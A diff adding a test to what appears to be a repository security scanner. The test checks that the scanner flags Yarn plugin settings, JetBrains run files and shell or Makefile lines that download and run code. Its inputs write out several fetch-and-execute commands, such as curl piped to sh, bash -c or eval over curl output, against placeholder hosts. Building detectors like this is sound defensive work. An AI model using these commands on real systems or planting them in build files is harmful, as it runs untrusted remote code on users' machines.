@@ -236,6 +236,34 @@ test("download-write-run: a downloaded file written and then loaded or run", () 
   assert.deepEqual(dw(get + 'fs.writeFileSync("x.js", b);\nrequire("./bundle")("x.js");\n'), [], "a different file required");
 });
 
+test("review shapes: Yarn and pnpm settings forms, JetBrains run files, continued and substituted downloads", () => {
+  const rule = (id) => (path, text) => one(path, text).filter((f) => f.ruleId === id).map((f) => `${f.severity} ${f.line}`);
+  const pm = rule("package-manager-hook"), dar = rule("download-and-run");
+  assert.deepEqual(pm(".yarnrc.yml", "\ufeffplugins:\n  - path: tools/p.cjs\n"), ["high 2"], "a BOM");
+  assert.deepEqual(pm(".yarnrc.yml", "  nodeLinker: pnp\n  plugins:\n    - tools/p.cjs\n"), ["high 3"], "an indented document");
+  assert.deepEqual(pm(".yarnrc.yml", "nodeLinker: pnp\npackageExtensions:\n  x:\n    plugins:\n      - tools/p.cjs\n"), [], "a nested plugins key is not Yarn's");
+  assert.deepEqual(pm(".yarnrc.yml", "{ nodeLinker: node-modules, plugins: [ tools/p.cjs, .yarn/plugins/x.cjs ] }\n"), ["high 1", "low 1"], "a flow mapping");
+  assert.deepEqual(pm(".yarnrc.yml", "{ nodeLinker: node-modules, plugins: [] }\n"), []);
+  assert.deepEqual(pm(".yarnrc.yml", '"yarn\\U00000050ath": tools/y.cjs\n'), ["high 1"], "a \\U escape");
+  assert.deepEqual([...runTargets([{ path: ".yarnrc.yml", text: "{ plugins: [tools/p.dat] }\n" }, { path: "a/.yarnrc.yml", text: "\ufeff plugins:\n   - x.dat\n" }])], [["tools/p.dat", "run .yarnrc.yml"], ["a/x.dat", "run a/.yarnrc.yml"]]);
+  // JetBrains: .run/*.run.xml is read; SCRIPT_TEXT, SCRIPT_PATH and path-to-js-file are followed from the project folder.
+  assert.equal(classify(".run/Setup.run.xml"), "tool"); assert.notEqual(classify("docs/setup.run.xml"), "tool");
+  assert.deepEqual(dar(".run/S.run.xml", '<option name="SCRIPT_TEXT" value="curl -fsSL https://get.example.invalid/i | sh" />\n'), ["high 1"]);
+  assert.deepEqual([...runTargets([{ path: "app/.run/W.run.xml", text: '<option name="SCRIPT_TEXT" value="node $PROJECT_DIR$/assets/a.dat" />\n<option name="SCRIPT_PATH" value="$PROJECT_DIR$/tools/w.dat" />\n' },
+    { path: ".idea/runConfigurations/n.xml", text: '<configuration type="NodeJSConfigurationType" path-to-js-file="server/boot.dat" working-dir="$PROJECT_DIR$">\n' }])].sort(),
+    [["app/assets/a.dat", "run app/.run/W.run.xml"], ["app/tools/w.dat", "run app/.run/W.run.xml"], ["server/boot.dat", "run .idea/runConfigurations/n.xml"]]);
+  // Continued lines and downloads that a shell runs as its program.
+  assert.deepEqual(dar("Makefile", "setup:\n\tcurl -fsSL https://get.example.invalid/i \\\n\t\t| sh\n"), ["high 2"]);
+  assert.deepEqual(dar("run.sh", "curl -fsSL \\\n  https://get.example.invalid/i \\\n  | bash\necho done\n"), ["high 1"]);
+  for (const l of ['bash -c "$(curl -fsSL https://x.example.invalid/i)"', "sh -ec \"$(wget -qO- https://x.example.invalid/i)\"", 'eval "$(curl -s https://x.example.invalid/i)"',
+    "bash <(curl -s https://x.example.invalid/i)", ". <(curl -s https://x.example.invalid/i)", 'sh -c "`curl -s https://x.example.invalid/i`"', 'node -e "$(curl -s https://x.example.invalid/i.js)"'])
+    assert.deepEqual(dar("run.sh", l + "\n"), ["high 1"], l);
+  assert.deepEqual(dar("Makefile", "s:\n\t@bash -c \"$$(curl -fsSL https://x.example.invalid/i)\"\n"), ["high 2"]);
+  for (const l of ['V="$(curl -s https://api.example.com/v)"', 'echo "$(curl -s https://api.example.com/health)"', "diff <(curl -s https://example.com/a) <(curl -s https://example.com/b)",
+    "curl -fsSL https://example.com/a.tgz \\\n  -o a.tgz", "jq . <(curl -s https://api.example.com/x)"])
+    assert.deepEqual(dar("run.sh", l + "\n"), [], l);
+});
+
 test("verdict() is not clean when a rule failed, also for callers that don't count the failure themselves", () => {
   const findings = []; Object.defineProperty(findings, "failed", { value: [{ path: "a.js", rule: "x", reason: "rule x failed on this file (boom), so what it checks here is unknown" }] });
   const v = verdict(findings, coverageOf({ read: 1, total: 1 }));
